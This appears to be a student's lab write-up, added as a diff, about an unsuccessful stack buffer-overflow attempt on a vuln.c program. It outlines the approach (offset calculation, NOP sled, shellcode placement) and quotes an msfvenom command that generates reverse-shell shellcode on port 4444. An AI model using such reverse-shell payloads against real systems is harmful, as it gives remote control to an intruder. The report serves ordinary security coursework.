@@ -1,0 +1,5 @@
+#Lab 3: Buffer Overflow
+When I tried to perform a smashing attack on vuln.c. I created an exploit.c that would calculate the target address given the current stack pointer address and calculated offset to overwrite the return address. Afterwards, the code would add NOP sled to move through the addresses and fill the buffer with the target address. The shellcode, given by using "msfvenom -p linux/x64/shell_reverse_tcp LHOST=_____ LPORT=4444 -f c" with my ip address and at port 4444, would then be inserted within the buffer. The result is badfile containing the payload/shellcode. 
+#Challenges
+Unfortunately when I would try to run vuln.c after compiling vuln.c and exploit.c, there would be no reverse shell popping up. I was either not able to find the right offset after analyzing gdb ./vuln or my shellcode wasn't working correctly. When I ran vuln.c, I would only see that "=== Returned Properly ===" and there was no indication from my other terminal with a port 4444 listening that the connection was made. 
+
